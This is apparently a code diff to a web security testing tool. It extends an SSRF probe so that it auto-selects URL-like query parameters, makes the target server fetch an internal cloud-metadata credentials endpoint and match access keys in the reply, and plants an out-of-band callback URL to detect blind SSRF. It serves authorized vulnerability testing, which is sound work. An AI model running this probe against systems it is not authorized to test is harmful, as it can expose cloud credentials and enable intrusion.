@@ -56,6 +56,24 @@ def _first_param(base_url):
     return parse_qsl(urlparse(base_url).query, keep_blank_values=True)[0][0] if urlparse(base_url).query else ""
 
 
+# Parameter names that typically carry a URL/host the server will fetch — the
+# natural injection point for SSRF (and its blind, out-of-band variant).
+_URLISH_PARAMS = ("url", "uri", "u", "dest", "destination", "callback", "cb", "next",
+                  "target", "redirect", "redir", "return", "link", "fetch", "load",
+                  "src", "site", "host", "domain", "path", "file", "image", "img",
+                  "feed", "proxy", "webhook")
+
+
+def _url_param(base_url):
+    """Pick the query param most likely to be fetched server-side (SSRF sink):
+    the first URL-ish name present, else the first param, else ''."""
+    names = [k for k, _ in parse_qsl(urlparse(base_url).query, keep_blank_values=True)]
+    for cand in _URLISH_PARAMS:
+        if cand in names:
+            return cand
+    return names[0] if names else ""
+
+
 _NO_PARAM_MSG = ("No query parameter on this URL to inject into (and it isn't the bundled demo "
                  "app). Point the probe at a real endpoint that takes a parameter, e.g. via the "
                  "Verify page's endpoint-URL override, or run JS/endpoint discovery first.")
@@ -236,18 +254,56 @@ class SSRF(WebProbe):
                    "destinations; never fetch user-supplied URLs directly.")
 
     def execute(self, base_url, http):
+        from .. import oast
+        out = []
+        param = _url_param(base_url)
+
+        # 1) In-band check (unchanged): have the server read an internal metadata
+        #    URL and look for the trophy reflected back in the response.
         internal = "http://127.0.0.1:9010/latest/meta-data/credentials"
-        url = urljoin(base_url, "/fetch?url=" + quote(internal))
-        s, r = _req(http, "GET", url, "Ask the server to fetch an internal metadata URL")
-        text = r.text if r is not None else ""
-        m = re.search(r"(DAGGER-METADATA\{[^}]+\}|AccessKeyId|SecretAccessKey)", text)
-        success = bool(m)
-        evidence = (re.search(r"DAGGER-METADATA\{[^}]+\}", text) or [None])[0] if success else ""
-        evidence = evidence.group(0) if hasattr(evidence, "group") else (m.group(0) if m else "")
-        rationale = ("Server retrieved internal-only metadata on our behalf — SSRF confirmed."
-                     if success else "Server did not fetch the internal resource.")
-        return [AttemptRec("internal-metadata-fetch", self.objective, [s],
-                           success, 1.0 if success else 0.0, evidence, rationale)]
+        direct_url = (urljoin(base_url, "/fetch?url=" + quote(internal)) if _is_demo_target(base_url)
+                      else _param_url(base_url, param, internal, None))
+        if direct_url is not None:
+            s, r = _req(http, "GET", direct_url, "Ask the server to fetch an internal metadata URL")
+            text = r.text if r is not None else ""
+            m = re.search(r"(DAGGER-METADATA\{[^}]+\}|AccessKeyId|SecretAccessKey)", text)
+            if m:
+                ev = re.search(r"DAGGER-METADATA\{[^}]+\}", text)
+                evidence = ev.group(0) if ev else m.group(0)
+                out.append(AttemptRec("internal-metadata-fetch", self.objective, [s], True, 1.0,
+                                      evidence,
+                                      "Server retrieved internal-only metadata on our behalf — SSRF confirmed."))
+
+        # 2) Blind, out-of-band check: plant a callback URL we control. A
+        #    server-side fetch of it is proof even when NOTHING is reflected in
+        #    the response — the blind-SSRF case an in-band check always misses.
+        #    Only runs when OAST is enabled and we have somewhere to inject.
+        if not out and oast.enabled():
+            sess = oast.start()
+            if sess is not None:
+                oast_url = (urljoin(base_url, "/fetch?url=" + quote(sess.url)) if _is_demo_target(base_url)
+                            else _param_url(base_url, param, sess.url, None))
+                if oast_url is not None:
+                    s, _ = _req(http, "GET", oast_url,
+                                "Plant an out-of-band callback URL (blind SSRF)")
+                    hits = sess.wait(timeout=config.OAST_WAIT_SECONDS)
+                    if hits:
+                        h = hits[0]
+                        ev = ("out-of-band callback received — correlation %s: %s request from %s"
+                              % (sess.correlation_id, h.get("method", "?"), h.get("remote", "?")))
+                        out.append(AttemptRec("blind-ssrf-oast", self.objective, [s], True, 1.0, ev,
+                                              "Target fetched our out-of-band callback URL — blind SSRF "
+                                              "confirmed (no response reflection needed)."))
+                    else:
+                        out.append(AttemptRec("blind-ssrf-oast", self.objective, [s], False, 0.0, "",
+                                              "No out-of-band callback within the wait window — server did "
+                                              "not fetch the planted URL."))
+
+        if not out:
+            msg = ("Server did not fetch the internal resource." if direct_url is not None
+                   else _NO_PARAM_MSG)
+            out.append(AttemptRec("internal-metadata-fetch", self.objective, [], False, 0.0, "", msg))
+        return out
 
 
 @register
